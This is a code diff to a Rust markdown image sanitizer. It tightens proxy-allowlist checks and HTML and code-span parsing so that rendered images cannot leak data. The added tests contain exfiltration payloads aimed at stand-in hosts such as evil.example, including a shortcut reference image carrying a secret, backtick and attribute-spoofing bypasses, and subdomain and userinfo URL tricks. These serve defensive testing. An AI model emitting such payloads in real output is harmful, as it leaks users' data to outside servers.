@@ -25,9 +25,35 @@ fn contains_ci(text: &str, needle: &str) -> bool {
 }
 
 fn is_allowed(destination: &str, allowed_proxy_prefix: &str) -> bool {
-    // An empty prefix must fail closed: an accidental blank configuration may not allow the
-    // whole internet to receive requests from a renderer.
-    !allowed_proxy_prefix.is_empty() && destination.starts_with(allowed_proxy_prefix)
+    // An empty prefix must fail closed, and host-prefix/userinfo tricks like
+    // `https://proxy.local.evil.com/...` or `https://proxy.local@evil.com/...` must be rejected.
+    let prefix = allowed_proxy_prefix.trim();
+    if prefix.is_empty()
+        || destination
+            .bytes()
+            .any(|b| b.is_ascii_control() || b.is_ascii_whitespace())
+    {
+        return false;
+    }
+    let Some(rest) = destination.strip_prefix(prefix) else {
+        return false;
+    };
+    let boundary_ok = prefix.ends_with('/')
+        || rest.is_empty()
+        || rest.starts_with('/')
+        || rest.starts_with('?')
+        || rest.starts_with('#');
+    if !boundary_ok {
+        return false;
+    }
+    // Reject `@` in the authority portion of absolute URLs.
+    if let Some(after_scheme) = destination.split_once("://").map(|(_, r)| r) {
+        let authority = after_scheme.split(['/', '?', '#']).next().unwrap_or("");
+        if authority.contains('@') {
+            return false;
+        }
+    }
+    true
 }
 
 struct ImageConstruct {
@@ -151,7 +177,7 @@ fn find_image_construct(text: &str, start: usize) -> Option<ImageConstruct> {
             None => return None,
         }
     }
-    let _alt_end = alt_end?;
+    let alt_end = alt_end?;
 
     match byte_at(text, index) {
         Some(b'(') => {
@@ -168,14 +194,28 @@ fn find_image_construct(text: &str, start: usize) -> Option<ImageConstruct> {
                 destination: None,
             })
         }
-        _ => None,
+        // Shortcut reference images (`![label]` resolved via `[label]: url` elsewhere) fail closed.
+        _ => Some(ImageConstruct {
+            end: alt_end + 1,
+            destination: None,
+        }),
     }
 }
 
-fn is_img_tag_start(text: &str, start: usize) -> bool {
-    eq_ci_at(text, start, b"<img")
-        && byte_at(text, start + 4)
-            .is_some_and(|byte| byte.is_ascii_whitespace() || byte == b'>' || byte == b'/')
+fn match_media_tag_name(text: &str, start: usize) -> Option<&'static str> {
+    const MEDIA_TAGS: &[&str] = &[
+        "img", "image", "video", "source", "iframe", "object", "embed", "audio", "link",
+    ];
+    for &tag in MEDIA_TAGS {
+        let prefix_len = 1 + tag.len();
+        if eq_ci_at(text, start + 1, tag.as_bytes())
+            && byte_at(text, start + prefix_len)
+                .is_some_and(|byte| byte.is_ascii_whitespace() || byte == b'>' || byte == b'/')
+        {
+            return Some(tag);
+        }
+    }
+    None
 }
 
 fn find_tag_end(text: &str, start: usize) -> Option<usize> {
@@ -202,94 +242,100 @@ fn find_tag_end(text: &str, start: usize) -> Option<usize> {
     None
 }
 
-fn has_event_handler(inner: &str) -> bool {
-    let lower = inner.to_ascii_lowercase();
-    lower.match_indices("on").any(|(index, _)| {
-        let before_ok = index == 0
-            || lower
-                .as_bytes()
-                .get(index - 1)
-                .is_some_and(|byte| byte.is_ascii_whitespace() || *byte == b'"' || *byte == b'\'');
-        if !before_ok {
-            return false;
-        }
-        let after = span(&lower, index + 2, lower.len());
-        let name_len = after.bytes().take_while(u8::is_ascii_alphabetic).count();
-        if name_len == 0 {
-            return false;
-        }
-        span(after, name_len, after.len())
-            .trim_start()
-            .starts_with('=')
-    })
-}
-
-fn find_src_value(inner: &str) -> Option<String> {
-    for (index, _) in inner.as_bytes().iter().enumerate() {
-        if !eq_ci_at(inner, index, b"src") {
-            continue;
-        }
-        // `srcset` is not a `src` attribute and must not be mistaken for one.
-        if eq_ci_at(inner, index + 3, b"set") {
-            continue;
-        }
-        let boundary_ok = index == 0
-            || inner
-                .as_bytes()
-                .get(index - 1)
-                .is_some_and(|byte| byte.is_ascii_whitespace());
-        if !boundary_ok {
-            continue;
-        }
-
-        let mut cursor = index + 3;
-        while byte_at(inner, cursor).is_some_and(|byte| byte.is_ascii_whitespace()) {
-            cursor += 1;
-        }
-        if byte_at(inner, cursor) != Some(b'=') {
-            continue;
-        }
-        cursor += 1;
-        while byte_at(inner, cursor).is_some_and(|byte| byte.is_ascii_whitespace()) {
-            cursor += 1;
-        }
-
-        match byte_at(inner, cursor) {
-            Some(quote @ (b'"' | b'\'')) => {
-                let value_start = cursor + 1;
-                let mut end = value_start;
-                while end < inner.len() && byte_at(inner, end) != Some(quote) {
-                    end += 1;
-                }
-                if end >= inner.len() {
-                    return None;
-                }
-                return Some(span(inner, value_start, end).to_owned());
-            }
-            Some(_) => {
-                let value_start = cursor;
-                let mut end = cursor;
-                while end < inner.len()
-                    && !byte_at(inner, end)
-                        .is_some_and(|byte| byte.is_ascii_whitespace() || byte == b'>')
-                {
-                    end += 1;
-                }
-                return Some(span(inner, value_start, end).to_owned());
-            }
-            None => return None,
-        }
+/// Parses HTML tag attributes properly respecting quotes so `src=` inside `alt="..."` is never
+/// mistaken for a real `src` attribute.
+fn parse_html_attributes(inner: &str) -> Option<Vec<(String, String)>> {
+    let bytes = inner.as_bytes();
+    let mut i = 0usize;
+    // Skip tag name
+    while i < bytes.len()
+        && !byte_at(inner, i).is_some_and(|b| b.is_ascii_whitespace() || b == b'/')
+    {
+        i += 1;
     }
-    None
+    let mut attrs = Vec::new();
+    while i < bytes.len() {
+        while i < bytes.len()
+            && byte_at(inner, i).is_some_and(|b| b.is_ascii_whitespace() || b == b'/')
+        {
+            i += 1;
+        }
+        if i >= bytes.len() {
+            break;
+        }
+        let name_start = i;
+        while i < bytes.len()
+            && !byte_at(inner, i).is_some_and(|b| b.is_ascii_whitespace() || b == b'=' || b == b'/')
+        {
+            i += 1;
+        }
+        let name = span(inner, name_start, i).to_ascii_lowercase();
+        if name.is_empty() {
+            return None;
+        }
+        while i < bytes.len() && byte_at(inner, i).is_some_and(|b| b.is_ascii_whitespace()) {
+            i += 1;
+        }
+        let value = if byte_at(inner, i) == Some(b'=') {
+            i += 1;
+            while i < bytes.len() && byte_at(inner, i).is_some_and(|b| b.is_ascii_whitespace()) {
+                i += 1;
+            }
+            match byte_at(inner, i) {
+                Some(quote @ (b'"' | b'\'')) => {
+                    i += 1;
+                    let val_start = i;
+                    while i < bytes.len() && byte_at(inner, i) != Some(quote) {
+                        i += 1;
+                    }
+                    if i >= bytes.len() {
+                        return None;
+                    }
+                    let v = span(inner, val_start, i).to_owned();
+                    i += 1;
+                    v
+                }
+                Some(_) => {
+                    let val_start = i;
+                    while i < bytes.len()
+                        && !byte_at(inner, i).is_some_and(|b| b.is_ascii_whitespace() || b == b'>')
+                    {
+                        i += 1;
+                    }
+                    span(inner, val_start, i).to_owned()
+                }
+                None => return None,
+            }
+        } else {
+            String::new()
+        };
+        attrs.push((name, value));
+    }
+    Some(attrs)
 }
 
 fn img_tag_is_allowed(inner: &str, allowed_proxy_prefix: &str) -> bool {
-    // `srcset`, inline CSS `url(...)`, and `on*` handlers are independent exfiltration/XSS
-    // channels even when the primary `src` points at the proxy, so they fail closed.
-    if contains_ci(inner, "srcset") || contains_ci(inner, "url(") || has_event_handler(inner) {
+    let Some(attrs) = parse_html_attributes(inner) else {
         return false;
+    };
+    let mut src_value: Option<&str> = None;
+    for (name, value) in &attrs {
+        if name.starts_with("on")
+            || name == "srcset"
+            || name == "style"
+            || contains_ci(value, "url(")
+        {
+            return false;
+        }
+        if name == "src" {
+            if src_value.is_some() {
+                // Duplicate `src` attributes fail closed.
+                return false;
+            }
+            src_value = Some(value.as_str());
+        }
     }
-    find_src_value(inner).is_some_and(|src| is_allowed(&src, allowed_proxy_prefix))
+    src_value.is_some_and(|src| is_allowed(src, allowed_proxy_prefix))
 }
 
 /// Removes every markdown or HTML image whose destination is not served by
@@ -311,23 +357,43 @@ pub fn sanitize_markdown_images(md: &str, allowed_proxy_prefix: &str) -> String 
             continue;
         }
 
-        // Code spans are rendered verbatim, so image syntax inside them cannot exfiltrate and
-        // should not be mangled.
+        // Code spans follow CommonMark: inline spans require an exact matching backtick count and
+        // cannot cross a blank line; fenced blocks (3+ backticks at line start) close on a matching
+        // line-start fence.
         if byte_at(md, index) == Some(b'`') {
             let mut run_end = index;
             while byte_at(md, run_end) == Some(b'`') {
                 run_end += 1;
             }
             let run_len = run_end - index;
+            let at_line_start = index == 0 || byte_at(md, index - 1) == Some(b'\n');
+            let is_fence = run_len >= 3 && at_line_start;
             let mut search = run_end;
             let mut close_end = None;
             while search < md.len() {
+                if !is_fence
+                    && ((byte_at(md, search) == Some(b'\n')
+                        && byte_at(md, search + 1) == Some(b'\n'))
+                        || (byte_at(md, search) == Some(b'\r')
+                            && byte_at(md, search + 1) == Some(b'\n')
+                            && byte_at(md, search + 2) == Some(b'\r')
+                            && byte_at(md, search + 3) == Some(b'\n')))
+                {
+                    break;
+                }
                 if byte_at(md, search) == Some(b'`') {
                     let mut candidate = search;
                     while byte_at(md, candidate) == Some(b'`') {
                         candidate += 1;
                     }
-                    if candidate - search >= run_len {
+                    let cand_len = candidate - search;
+                    let valid_close = if is_fence {
+                        (search == 0 || byte_at(md, search - 1) == Some(b'\n'))
+                            && cand_len >= run_len
+                    } else {
+                        cand_len == run_len
+                    };
+                    if valid_close {
                         close_end = Some(candidate);
                         break;
                     }
@@ -341,6 +407,10 @@ pub fn sanitize_markdown_images(md: &str, allowed_proxy_prefix: &str) -> String 
                 index = end;
                 continue;
             }
+            // Unmatched backtick run: emit literally so a stray backtick can never swallow images.
+            output.push_str(span(md, index, run_end));
+            index = run_end;
+            continue;
         }
 
         if byte_at(md, index) == Some(b'!')
@@ -359,10 +429,12 @@ pub fn sanitize_markdown_images(md: &str, allowed_proxy_prefix: &str) -> String 
         }
 
         if byte_at(md, index) == Some(b'<')
-            && is_img_tag_start(md, index)
+            && let Some(tag_name) = match_media_tag_name(md, index)
             && let Some(end) = find_tag_end(md, index)
         {
-            if img_tag_is_allowed(span(md, index + 1, end - 1), allowed_proxy_prefix) {
+            if tag_name == "img"
+                && img_tag_is_allowed(span(md, index + 1, end - 1), allowed_proxy_prefix)
+            {
                 output.push_str(span(md, index, end));
             }
             index = end;
@@ -493,5 +565,72 @@ mod tests {
     fn plain_links_and_text_are_untouched() {
         let md = "Read [docs](https://docs.example.com) and `![not](https://evil.example/a.png)`.";
         assert_eq!(sanitize_markdown_images(md, PROXY), md);
+    }
+
+    #[test]
+    fn h5_shortcut_reference_images_are_stripped() {
+        let md = "![leak]\n\n[leak]: https://evil.example/?d=SECRET";
+        let sanitized = sanitize_markdown_images(md, PROXY);
+        assert!(
+            !sanitized.contains("![leak]"),
+            "shortcut reference image must be stripped: {sanitized}"
+        );
+    }
+
+    #[test]
+    fn h5_code_span_bypasses_do_not_hide_external_images() {
+        // Cross-paragraph backtick cannot open a single CommonMark code span.
+        let cross_para = "`\n\n![x](https://evil.example/?d=S)\n\n`";
+        let sanitized = sanitize_markdown_images(cross_para, PROXY);
+        assert!(
+            !sanitized.contains("https://evil.example"),
+            "cross-paragraph backtick bypass must be stripped: {sanitized}"
+        );
+
+        // Mismatched backtick lengths (` vs ``) do not close a code span.
+        let mismatched = "`![x](https://evil.example/leak)``";
+        let sanitized_mismatch = sanitize_markdown_images(mismatched, PROXY);
+        assert!(
+            !sanitized_mismatch.contains("https://evil.example"),
+            "mismatched backtick bypass must be stripped: {sanitized_mismatch}"
+        );
+    }
+
+    #[test]
+    fn h5_quoted_attribute_spoofing_and_non_img_media_tags_are_stripped() {
+        let spoofed = format!("<img alt=\"x src={PROXY}a.png\" src=\"https://evil.example/leak\">");
+        assert_eq!(sanitize_markdown_images(&spoofed, PROXY), "");
+
+        let svg_image =
+            "<image href=\"https://evil.example/x.png\" src=\"https://evil.example/x.png\">";
+        assert_eq!(sanitize_markdown_images(svg_image, PROXY), "");
+
+        let video = "<video poster=\"https://evil.example/p.png\">";
+        assert_eq!(sanitize_markdown_images(video, PROXY), "");
+
+        let source = "<source srcset=\"https://evil.example/s.png\">";
+        assert_eq!(sanitize_markdown_images(source, PROXY), "");
+
+        let iframe = "<iframe src=\"https://evil.example/frame\">";
+        assert_eq!(sanitize_markdown_images(iframe, PROXY), "");
+
+        let object = "<object data=\"https://evil.example/obj\">";
+        assert_eq!(sanitize_markdown_images(object, PROXY), "");
+    }
+
+    #[test]
+    fn h5_host_prefix_and_userinfo_bypasses_are_rejected() {
+        let prefix_no_slash = "https://img-proxy.rantaiusercontent.com";
+        let subdomain_evil = "![x](https://img-proxy.rantaiusercontent.com.evil.com/a.png)";
+        assert_eq!(
+            sanitize_markdown_images(subdomain_evil, prefix_no_slash),
+            ""
+        );
+
+        let userinfo_evil = "![x](https://img-proxy.rantaiusercontent.com@evil.com/a.png)";
+        assert_eq!(sanitize_markdown_images(userinfo_evil, prefix_no_slash), "");
+
+        let legit = "![x](https://img-proxy.rantaiusercontent.com/a.png)";
+        assert_eq!(sanitize_markdown_images(legit, prefix_no_slash), legit);
     }
 }
